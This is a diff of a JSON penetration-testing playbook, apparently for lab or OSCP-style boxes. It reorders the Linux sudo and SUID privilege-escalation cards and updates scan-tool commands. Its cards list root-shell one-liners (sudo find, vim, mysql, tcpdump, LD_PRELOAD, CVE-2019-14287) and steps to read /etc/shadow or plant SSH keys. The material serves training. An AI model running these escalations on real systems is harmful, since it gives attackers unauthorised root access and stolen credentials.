@@ -651,12 +651,20 @@
   ],
   "commands": [
    {
-    "cmd": "searchmap --xml scans/$BOXNAME_targeted_nmap.xml",
-    "explanation": "Read this box’s saved service scan and display the report in the terminal."
+    "cmd": "searchmap_plus --xml scans/$BOXNAME_targeted_nmap.xml",
+    "explanation": "What to do on this box, in order: quick wins (top 3 CVEs, default logins), open files, hidden pages, forms, password guessing. Work it from the top; an unverified CVE needs its version checked first."
    },
    {
-    "cmd": "searchsploit '<product>' '<version>'",
-    "explanation": "The manual check for one specific product and version, and the one to trust when automated correlation is ambiguous"
+    "cmd": "searchmap --xml scans/$BOXNAME_targeted_nmap.xml",
+    "explanation": "The same scan port by port: every CVE match, login and next step for each service."
+   },
+   {
+    "cmd": "searchmap page 'http://$IP/<page>'",
+    "explanation": "Every time you find a new page: prints the commands that test its forms and parameters."
+   },
+   {
+    "cmd": "searchmap_plus --xml scans/$BOXNAME_targeted_nmap.xml --cred '<USER>:<PASS>'",
+    "explanation": "Every time you find a login: prints it ready to try on every service of this box that takes one."
    }
   ],
   "expected": "A ranked attack-surface table: CVE, match, impact, what you need, and the exploit to read. A purple !! after a CVE is the go-first mark: version confirmed, remote, no login needed, RCE or upload or auth bypass, with a known-exploited flag or a Metasploit module behind it. The match column says how sure the version fit is: confirmed, likely, unverified, weak. If it prints 'no ready exploit for any of these', a CVE is probably not the way in: work configuration and credentials. An empty result with no network is a tool problem, not a clean bill of health.",
@@ -676,6 +684,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "searchsploit '<product>' '<version>'",
+    "explanation": "The manual check for one specific product and version, and the one to trust when automated correlation is ambiguous"
+   },
    {
     "cmd": "searchmap doctor",
     "explanation": "Checks searchmap's own dependencies, connectivity and policy settings — run this first if results look empty or wrong"
@@ -13659,12 +13671,12 @@
   "description": "Before any privesc tool, gather context manually. Know who you are, what kernel runs, what's listening, who else is logged in, and what's mounted. This takes 60 seconds and shapes your entire approach.",
   "commands": [
    {
-    "cmd": "id && whoami && groups",
-    "explanation": "Your UID, GID and every group. Read the group list carefully - docker, lxd, lxc, disk, adm, sudo and shadow are each a route of their own"
+    "cmd": "id; sudo -l",
+    "explanation": "Your groups, then what you may run as root. docker, lxd, disk, adm and shadow are each a route of their own. A password prompt means untested: run it again for every user whose password you find."
    },
    {
-    "cmd": "uname -a && cat /etc/os-release",
-    "explanation": "Kernel release and distribution. Record it now, use it last - this is context, not a plan"
+    "cmd": "find / -perm -4000 -type f 2>/dev/null; getcap -r / 2>/dev/null",
+    "explanation": "SUID files and capabilities. Look up anything that is not standard on GTFOBins."
    },
    {
     "cmd": "ps auxww | grep -v '\\[' | head -40",
@@ -13723,7 +13735,7 @@
     "need": "shell"
    }
   ],
-  "expected": "id prints uid, gid and the groups= list. uname prints one line and /etc/os-release prints NAME, VERSION and ID keys. The process list prints a USER, PID and COMMAND table where the command column holds full paths and arguments. ss prints Netid, State and Local Address:Port rows. df and mount print filesystem tables.",
+  "expected": "id prints uid, gid and the groups= list, and sudo -l prints your rules, a refusal or a password prompt. The SUID search prints full paths, 15 to 30 on a stock install. uname prints one line and /etc/os-release prints NAME, VERSION and ID keys. The process list prints a USER, PID and COMMAND table where the command column holds full paths and arguments. ss prints Netid, State and Local Address:Port rows. df and mount print filesystem tables.",
   "interpretation": "This is sixty seconds that prevents an hour of pointless work, and the most valuable line in it is the group list. Membership of docker, lxd or lxc is effectively root and has its own card. disk means you can read the raw device and so any file on it, including /etc/shadow. adm means you can read the logs. sudo or wheel means sudo -l is the very next thing you run. shadow means you can read the hashes directly. If none of those appear, note it and move on rather than re-reading id. From the process list, the useful observations are a service running as root that is not part of the distribution, a script invoked by an interpreter with a path under /opt or /usr/local, and a process whose command line contains a password - which happens more than it should. From the socket list, pull out the loopback-only services. Two cautions. The process list is a snapshot, so anything short-lived is invisible here and pspy is the tool for that. And the kernel version is the most over-used piece of information in Linux privilege escalation: write it down, then work the configuration vectors, because a version match is not an exploitable kernel and a failed kernel exploit can panic the box and cost you a revert. A clean run of this card never yields nothing - at minimum you now know your groups and what is listening - so treat it as the map and tick it off. The three questions from the services intro apply here too: a kernel exploit is a known vulnerability, SUID binaries, sudo rules and cron jobs are misconfigurations, passwords in config files are credentials - work them in that order of cost, cheapest and safest first.",
   "decision": [
    {
@@ -13733,7 +13745,7 @@
    {
     "set": "done_none",
     "when": "Everything ran and the picture is an ordinary single-user box with no interesting groups and nothing custom running - COMPLETE, continue with the enumeration cards in order.",
-    "next": "v3-lpe-3"
+    "next": "v3-sa-30"
    },
    {
     "set": "review",
@@ -13745,6 +13757,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "uname -a && cat /etc/os-release",
+    "explanation": "Kernel release and distribution. Record it now, use it last - this is context, not a plan"
+   },
    {
     "cmd": "ip a && ip route && cat /etc/resolv.conf",
     "explanation": "Interfaces, routes and DNS. A second interface means there is somewhere to pivot to, and the resolver often names the domain"
@@ -13803,8 +13819,8 @@
    },
    {
     "see": "Nothing jumps out",
-    "then": "Normal. Run linPEAS, read it with peasread, then SUID, capabilities, writable files in order",
-    "next": "v3-sa-28"
+    "then": "Normal. Work the sudo, SUID and password cards in order, then run linPEAS and read it with peasread",
+    "next": "v3-sa-30"
    }
   ]
  },
@@ -13907,6 +13923,235 @@
   ]
  },
  {
+  "id": "v3-sa-30",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Sudo permissions",
+  "description": "sudo -l is one of the first things to check. GTFOBins lists exploitation techniques for hundreds of binaries. Look for NOPASSWD entries.",
+  "commands": [
+   {
+    "cmd": "sudo -l",
+    "explanation": "The first command to run after id. Read the whole output, not just the NOPASSWD lines"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "Linux PrivEsc: Abusing SUDO",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-exploiting-sudo-rights/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish exactly what this account is permitted to run through sudo, and whether any of it converts into a root shell.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "This account's password, unless the rule is NOPASSWD. On a shell obtained through a web exploit you usually do not have it, and sudo -l will simply prompt"
+   }
+  ],
+  "expected": "Either a block beginning \"User <name> may run the following commands on <host>:\" followed by one or more rule lines, or \"Sorry, user <name> may not run sudo on <host>.\", or a password prompt. The rule lines show the run-as user in brackets, any tags such as NOPASSWD:, and the permitted command paths. Matching Defaults entries, including env_keep and secure_path, are printed above the rules.",
+  "interpretation": "Three outcomes, three different meanings, and people confuse them. A password prompt means sudo works and you do not know the password - that is not a no-findings result, it is untested, and it is worth retrying the moment you recover any password for this user. \"may not run sudo\" is a clean negative. A rule list is the finding. When you have rules, read them precisely. The run-as user matters: (ALL) or (root) is what you want, while a rule permitting another service account is a lateral move rather than root. NOPASSWD means you need nothing else. A full path with no arguments usually means GTFOBins will have a one-liner. Two things that genuinely block you and look like they should not: a rule that pins the arguments, for instance permitting only /usr/bin/systemctl restart apache2, cannot be turned into a shell by appending your own flags, and a wildcard in the middle of a path is often the real bug instead. A rule on a shell script rather than a binary is usually the intended route - read the script, because what it calls, and whether it calls it by a relative path, is where the hole is. Do not forget the Defaults lines: env_keep entries, especially LD_PRELOAD and PYTHONPATH, are findings in their own right, and secure_path being present is what stops a PATH hijack from working through sudo.\n\nA GTFOBins vector that should work and does not may be blocked by AppArmor rather than wrong: check aa-status and the syslog, and move to the next permitted binary instead of debugging the first.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "One or more sudo rules listed - check each permitted binary on GTFOBins and read any script it points at. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "sudo ran and reported that this user may not run sudo here - COMPLETE, the route is elsewhere.",
+    "next": "v3-sa-29"
+   },
+   {
+    "set": "review",
+    "when": "sudo prompted for a password you do not have, or rules exist but every one has pinned arguments - retry when you find a password, and read the pinned commands for wildcards."
+   },
+   {
+    "set": "blocked",
+    "when": "sudo is not installed, or the shell has no TTY so sudo refuses to run at all - upgrade to a PTY, then retry."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo apt-get changelog apt",
+    "explanation": "A pager opened as root is a shell: !/bin/sh from inside it. The pattern applies to any sudo command that pages"
+   },
+   {
+    "cmd": "COMMAND=id; TF=$(mktemp); echo \"$COMMAND\" > $TF; chmod +x $TF; sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z $TF -Z root",
+    "explanation": "tcpdump -z runs a script as root. The course example, and it works whenever tcpdump is in sudo -l"
+   },
+   {
+    "cmd": "sudo -u '<user>' '<command>'",
+    "explanation": "Run an allowed command as the user the rule names. Substitute the user and command from your sudo -l output",
+    "note": "<user> and <command> are placeholders - fill them from your own sudo -l output, not from this line."
+   },
+   {
+    "cmd": "sudo /usr/bin/find . -exec /bin/sh \\; -quit",
+    "explanation": "GTFOBins route for find: -exec runs the shell with sudo's privileges, and -quit stops after the first match",
+    "note": "Only works if sudo -l actually lists find. If the rule pins arguments, this exact invocation will be refused."
+   },
+   {
+    "cmd": "sudo /usr/bin/vim -c ':!/bin/bash'",
+    "explanation": "GTFOBins route for vim: -c runs an ex command at startup, and :! shells out",
+    "note": "Only works if sudo -l lists vim (or vi, vim.basic, rvim). On a dumb reverse shell vim will fight you - get a PTY first."
+   },
+   {
+    "cmd": "sudo LD_PRELOAD=/tmp/pe.so '<allowed_command>'",
+    "explanation": "Only relevant when sudo -l shows env_keep+=LD_PRELOAD. Compile a shared library whose constructor drops a root shell, point LD_PRELOAD at it, and run any permitted command",
+    "note": "Needs env_keep+=LD_PRELOAD in the output and a compiler or a transferred .so. Without that line in sudo -l this does nothing at all."
+   },
+   {
+    "cmd": "sudo -u#-1 /bin/bash",
+    "explanation": "CVE-2019-14287. On sudo before 1.8.28, a rule that permits running as any user EXCEPT root can be turned into root by asking for UID -1",
+    "note": "Needs sudo older than 1.8.28 AND a rule of the (ALL, !root) shape. Check the version with sudo -V before spending time here."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "The rule has a wildcard path, such as (root) /bin/nice /notes/*: the * also matches ../ so /notes/../home/<you>/x.sh runs your own script as root (seen on Potato)."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "The rule runs a script that passes your input to exec(), eval() or a shell: type the command you want as the input, for example import os; os.system('/bin/sh')."
+   },
+   {
+    "cmd": "sudo mysql -e '\\! /bin/sh'",
+    "explanation": "sudo allows mysql: the client's shell escape is a root shell. The same idea applies to any allowed program with a shell escape (git -p help, then !/bin/sh).",
+    "env": "linux"
+   }
+  ],
+  "seeAlso": null
+ },
+ {
+  "id": "v3-sa-29",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "SUID / SGID binaries",
+  "description": "Binaries with SUID run as the file owner (usually root). Cross-reference unusual SUID binaries with GTFOBins for exploitation.",
+  "commands": [
+   {
+    "cmd": "find / -perm -4000 -type f 2>/dev/null",
+    "explanation": "Every SUID file on the box. 2>/dev/null is doing real work here - without it the permission-denied noise buries the results"
+   },
+   {
+    "cmd": "find / -perm -2000 -type f 2>/dev/null",
+    "explanation": "The same sweep for SGID. Less often the way in, but it is the one people skip"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "Linux PrivEsc using SUID Binaries",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-suid-binaries/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether this host carries a SUID or SGID binary that is not part of the distribution, because that is the single most common intended privilege-escalation route.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "A plain list of absolute paths, typically 15 to 30 lines on a stock install: /usr/bin/sudo, /usr/bin/su, /usr/bin/passwd, /usr/bin/chfn, /usr/bin/chsh, /usr/bin/gpasswd, /usr/bin/newgrp, /usr/bin/mount, /usr/bin/umount, /usr/bin/pkexec, /usr/bin/fusermount, /usr/lib/dbus-1.0/dbus-daemon-launch-helper and similar. The SGID list is shorter and is mostly /usr/bin/wall, /usr/bin/write, /usr/bin/ssh-agent, /usr/bin/crontab and the mail binaries.",
+  "interpretation": "The job here is subtraction. The list above is the standard set and none of it is a finding on its own - a SUID passwd or mount is how the system is supposed to look. What you are hunting for is anything else: a binary under /usr/local/bin or /opt, something in a user's home directory, a binary with a product or hostname in its name, or a well-known interpreter or utility that has no business being SUID. Anything that is both SUID root and listed on GTFOBins is the box, and the shortcut is to check the names you do not recognise against GTFOBins before you check anything else. A custom binary with no GTFOBins entry is still the lead - run strings on it and look for a command invoked by a relative path, which you can hijack with PATH. Two cautions worth the seconds. SUID on a file owned by a non-root user gives you that user, not root, which can still be a useful lateral step, so read the owner column rather than assuming root. And pkexec is standard, so its presence is not a finding, but it is also the binary PwnKit abuses - that is a patch-level question, not a misconfiguration, and it belongs on the kernel and known-exploit card. An empty or entirely standard list is a real result: the way up is somewhere else.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A non-standard SUID or SGID binary found - check it on GTFOBins, and run strings on it if it is custom. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "The sweep ran cleanly and every entry is part of the distribution - COMPLETE, this is not the route on this box.",
+    "next": "v3-sa-35"
+   },
+   {
+    "set": "review",
+    "when": "find was killed, the filesystem is huge or mounted read-only in odd places, or you only ran the filtered version - rerun the unfiltered sweep before trusting it."
+   },
+   {
+    "set": "blocked",
+    "when": "find is not present or the shell cannot run it - use the LinPEAS card or read /proc/mounts and search the obvious directories by hand."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "find / -perm -4000 -type f -exec ls -la {} \\; 2>/dev/null",
+    "explanation": "Same list with owner, group and mode, so you can see which binaries are SUID root as opposed to SUID some service account"
+   },
+   {
+    "cmd": "find / -perm -4000 ! -path '/usr/lib/*' ! -path '/snap/*' -type f 2>/dev/null",
+    "explanation": "The same sweep with two noisy path trees dropped, which shortens the list on a desktop-flavoured install",
+    "note": "The exclusions are a convenience, not a safe filter - a planted binary under /usr/lib or /snap would be hidden by this. Run the unfiltered version too."
+   },
+   {
+    "cmd": "find . -exec /bin/bash -p \\; -quit",
+    "explanation": "find itself is SUID: -p keeps the effective root UID, so this is a root shell. The same idea works for any SUID binary GTFOBins lists with a shell escape.",
+    "env": "linux"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "A SUID program that reads files (base32, base64, xxd, cat, mawk): read /root/.ssh/id_rsa or /etc/shadow with it. A SUID program that downloads (wget, curl, aria2c): fetch your public key into /root/.ssh/authorized_keys. A SUID interpreter or editor (php, python, vim, gdb, zsh, hping3, cpulimit): GTFOBins has the shell line."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "A SUID binary that is not part of the distribution (a vendor name such as Serv-U): searchsploit its name for a local exploit. A custom one: run strings on it - a command called without a full path means PATH hijack."
+   }
+  ],
+  "seeAlso": null
+ },
+ {
   "id": "v3-sa-35",
   "phase": "Standalone: Linux Privilege Escalation",
   "title": "Password hunting & credential reuse",
@@ -13976,7 +14221,8 @@
    },
    {
     "set": "done_none",
-    "when": "The sweeps and greps completed and nothing holds a usable secret - COMPLETE as a credential hunt, go back to the configuration vectors."
+    "when": "The sweeps and greps completed and nothing holds a usable secret - COMPLETE as a credential hunt, run linPEAS next.",
+    "next": "v3-sa-28"
    },
    {
     "set": "review",
@@ -14359,234 +14605,6 @@
   "tools": [],
   "links": [],
   "install": "peasread 2.2 is your own parser (~/peasread, on PATH) and reads both linPEAS and winPEAS. It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 30] [--lhost IP --lport N]. It prints START HERE (quick wins) then THEN CHECK THESE, each lead with the commands to paste (your tun0 address filled in), how you know it worked and what to try if not; KEEP IN MIND; kernel CVEs last. Writes <file>.html (copy buttons, tick off leads), .clean.txt and .json beside the capture. Replaces peas2json.py and json2html.py."
- },
- {
-  "id": "v3-sa-29",
-  "phase": "Standalone: Linux Privilege Escalation",
-  "title": "SUID / SGID binaries",
-  "description": "Binaries with SUID run as the file owner (usually root). Cross-reference unusual SUID binaries with GTFOBins for exploitation.",
-  "commands": [
-   {
-    "cmd": "find / -perm -4000 -type f 2>/dev/null",
-    "explanation": "Every SUID file on the box. 2>/dev/null is doing real work here - without it the permission-denied noise buries the results"
-   },
-   {
-    "cmd": "find / -perm -2000 -type f 2>/dev/null",
-    "explanation": "The same sweep for SGID. Less often the way in, but it is the one people skip"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Linux PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
-   },
-   {
-    "label": "GTFOBins",
-    "url": "https://gtfobins.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "GTFOBins",
-    "url": "https://gtfobins.github.io/"
-   },
-   {
-    "label": "PEASS-ng (LinPEAS/WinPEAS)",
-    "url": "https://github.com/peass-ng/PEASS-ng"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
-    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
-   },
-   {
-    "label": "Linux PrivEsc using SUID Binaries",
-    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-suid-binaries/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Find out whether this host carries a SUID or SGID binary that is not part of the distribution, because that is the single most common intended privilege-escalation route.",
-  "env": "linux",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   }
-  ],
-  "expected": "A plain list of absolute paths, typically 15 to 30 lines on a stock install: /usr/bin/sudo, /usr/bin/su, /usr/bin/passwd, /usr/bin/chfn, /usr/bin/chsh, /usr/bin/gpasswd, /usr/bin/newgrp, /usr/bin/mount, /usr/bin/umount, /usr/bin/pkexec, /usr/bin/fusermount, /usr/lib/dbus-1.0/dbus-daemon-launch-helper and similar. The SGID list is shorter and is mostly /usr/bin/wall, /usr/bin/write, /usr/bin/ssh-agent, /usr/bin/crontab and the mail binaries.",
-  "interpretation": "The job here is subtraction. The list above is the standard set and none of it is a finding on its own - a SUID passwd or mount is how the system is supposed to look. What you are hunting for is anything else: a binary under /usr/local/bin or /opt, something in a user's home directory, a binary with a product or hostname in its name, or a well-known interpreter or utility that has no business being SUID. Anything that is both SUID root and listed on GTFOBins is the box, and the shortcut is to check the names you do not recognise against GTFOBins before you check anything else. A custom binary with no GTFOBins entry is still the lead - run strings on it and look for a command invoked by a relative path, which you can hijack with PATH. Two cautions worth the seconds. SUID on a file owned by a non-root user gives you that user, not root, which can still be a useful lateral step, so read the owner column rather than assuming root. And pkexec is standard, so its presence is not a finding, but it is also the binary PwnKit abuses - that is a patch-level question, not a misconfiguration, and it belongs on the kernel and known-exploit card. An empty or entirely standard list is a real result: the way up is somewhere else.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A non-standard SUID or SGID binary found - check it on GTFOBins, and run strings on it if it is custom. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "The sweep ran cleanly and every entry is part of the distribution - COMPLETE, this is not the route on this box.",
-    "next": "v3-sa-30"
-   },
-   {
-    "set": "review",
-    "when": "find was killed, the filesystem is huge or mounted read-only in odd places, or you only ran the filtered version - rerun the unfiltered sweep before trusting it."
-   },
-   {
-    "set": "blocked",
-    "when": "find is not present or the shell cannot run it - use the LinPEAS card or read /proc/mounts and search the obvious directories by hand."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "find / -perm -4000 -type f -exec ls -la {} \\; 2>/dev/null",
-    "explanation": "Same list with owner, group and mode, so you can see which binaries are SUID root as opposed to SUID some service account"
-   },
-   {
-    "cmd": "find / -perm -4000 ! -path '/usr/lib/*' ! -path '/snap/*' -type f 2>/dev/null",
-    "explanation": "The same sweep with two noisy path trees dropped, which shortens the list on a desktop-flavoured install",
-    "note": "The exclusions are a convenience, not a safe filter - a planted binary under /usr/lib or /snap would be hidden by this. Run the unfiltered version too."
-   },
-   {
-    "cmd": "find . -exec /bin/bash -p \\; -quit",
-    "explanation": "find itself is SUID: -p keeps the effective root UID, so this is a root shell. The same idea works for any SUID binary GTFOBins lists with a shell escape.",
-    "env": "linux"
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "A SUID program that reads files (base32, base64, xxd, cat, mawk): read /root/.ssh/id_rsa or /etc/shadow with it. A SUID program that downloads (wget, curl, aria2c): fetch your public key into /root/.ssh/authorized_keys. A SUID interpreter or editor (php, python, vim, gdb, zsh, hping3, cpulimit): GTFOBins has the shell line."
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "A SUID binary that is not part of the distribution (a vendor name such as Serv-U): searchsploit its name for a local exploit. A custom one: run strings on it - a command called without a full path means PATH hijack."
-   }
-  ],
-  "seeAlso": null
- },
- {
-  "id": "v3-sa-30",
-  "phase": "Standalone: Linux Privilege Escalation",
-  "title": "Sudo permissions",
-  "description": "sudo -l is one of the first things to check. GTFOBins lists exploitation techniques for hundreds of binaries. Look for NOPASSWD entries.",
-  "commands": [
-   {
-    "cmd": "sudo -l",
-    "explanation": "The first command to run after id. Read the whole output, not just the NOPASSWD lines"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Linux PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
-   },
-   {
-    "label": "GTFOBins",
-    "url": "https://gtfobins.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "GTFOBins",
-    "url": "https://gtfobins.github.io/"
-   },
-   {
-    "label": "PEASS-ng (LinPEAS/WinPEAS)",
-    "url": "https://github.com/peass-ng/PEASS-ng"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
-    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
-   },
-   {
-    "label": "Linux PrivEsc: Abusing SUDO",
-    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-exploiting-sudo-rights/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Establish exactly what this account is permitted to run through sudo, and whether any of it converts into a root shell.",
-  "env": "linux",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "This account's password, unless the rule is NOPASSWD. On a shell obtained through a web exploit you usually do not have it, and sudo -l will simply prompt"
-   }
-  ],
-  "expected": "Either a block beginning \"User <name> may run the following commands on <host>:\" followed by one or more rule lines, or \"Sorry, user <name> may not run sudo on <host>.\", or a password prompt. The rule lines show the run-as user in brackets, any tags such as NOPASSWD:, and the permitted command paths. Matching Defaults entries, including env_keep and secure_path, are printed above the rules.",
-  "interpretation": "Three outcomes, three different meanings, and people confuse them. A password prompt means sudo works and you do not know the password - that is not a no-findings result, it is untested, and it is worth retrying the moment you recover any password for this user. \"may not run sudo\" is a clean negative. A rule list is the finding. When you have rules, read them precisely. The run-as user matters: (ALL) or (root) is what you want, while a rule permitting another service account is a lateral move rather than root. NOPASSWD means you need nothing else. A full path with no arguments usually means GTFOBins will have a one-liner. Two things that genuinely block you and look like they should not: a rule that pins the arguments, for instance permitting only /usr/bin/systemctl restart apache2, cannot be turned into a shell by appending your own flags, and a wildcard in the middle of a path is often the real bug instead. A rule on a shell script rather than a binary is usually the intended route - read the script, because what it calls, and whether it calls it by a relative path, is where the hole is. Do not forget the Defaults lines: env_keep entries, especially LD_PRELOAD and PYTHONPATH, are findings in their own right, and secure_path being present is what stops a PATH hijack from working through sudo.\n\nA GTFOBins vector that should work and does not may be blocked by AppArmor rather than wrong: check aa-status and the syslog, and move to the next permitted binary instead of debugging the first.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "One or more sudo rules listed - check each permitted binary on GTFOBins and read any script it points at. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "sudo ran and reported that this user may not run sudo here - COMPLETE, the route is elsewhere."
-   },
-   {
-    "set": "review",
-    "when": "sudo prompted for a password you do not have, or rules exist but every one has pinned arguments - retry when you find a password, and read the pinned commands for wildcards."
-   },
-   {
-    "set": "blocked",
-    "when": "sudo is not installed, or the shell has no TTY so sudo refuses to run at all - upgrade to a PTY, then retry."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "sudo apt-get changelog apt",
-    "explanation": "A pager opened as root is a shell: !/bin/sh from inside it. The pattern applies to any sudo command that pages"
-   },
-   {
-    "cmd": "COMMAND=id; TF=$(mktemp); echo \"$COMMAND\" > $TF; chmod +x $TF; sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z $TF -Z root",
-    "explanation": "tcpdump -z runs a script as root. The course example, and it works whenever tcpdump is in sudo -l"
-   },
-   {
-    "cmd": "sudo -u '<user>' '<command>'",
-    "explanation": "Run an allowed command as the user the rule names. Substitute the user and command from your sudo -l output",
-    "note": "<user> and <command> are placeholders - fill them from your own sudo -l output, not from this line."
-   },
-   {
-    "cmd": "sudo /usr/bin/find . -exec /bin/sh \\; -quit",
-    "explanation": "GTFOBins route for find: -exec runs the shell with sudo's privileges, and -quit stops after the first match",
-    "note": "Only works if sudo -l actually lists find. If the rule pins arguments, this exact invocation will be refused."
-   },
-   {
-    "cmd": "sudo /usr/bin/vim -c ':!/bin/bash'",
-    "explanation": "GTFOBins route for vim: -c runs an ex command at startup, and :! shells out",
-    "note": "Only works if sudo -l lists vim (or vi, vim.basic, rvim). On a dumb reverse shell vim will fight you - get a PTY first."
-   },
-   {
-    "cmd": "sudo LD_PRELOAD=/tmp/pe.so '<allowed_command>'",
-    "explanation": "Only relevant when sudo -l shows env_keep+=LD_PRELOAD. Compile a shared library whose constructor drops a root shell, point LD_PRELOAD at it, and run any permitted command",
-    "note": "Needs env_keep+=LD_PRELOAD in the output and a compiler or a transferred .so. Without that line in sudo -l this does nothing at all."
-   },
-   {
-    "cmd": "sudo -u#-1 /bin/bash",
-    "explanation": "CVE-2019-14287. On sudo before 1.8.28, a rule that permits running as any user EXCEPT root can be turned into root by asking for UID -1",
-    "note": "Needs sudo older than 1.8.28 AND a rule of the (ALL, !root) shape. Check the version with sudo -V before spending time here."
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "The rule has a wildcard path, such as (root) /bin/nice /notes/*: the * also matches ../ so /notes/../home/<you>/x.sh runs your own script as root (seen on Potato)."
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "The rule runs a script that passes your input to exec(), eval() or a shell: type the command you want as the input, for example import os; os.system('/bin/sh')."
-   },
-   {
-    "cmd": "sudo mysql -e '\\! /bin/sh'",
-    "explanation": "sudo allows mysql: the client's shell escape is a root shell. The same idea applies to any allowed program with a shell escape (git -p help, then !/bin/sh).",
-    "env": "linux"
-   }
-  ],
-  "seeAlso": null
  },
  {
   "id": "v3-sa-31",
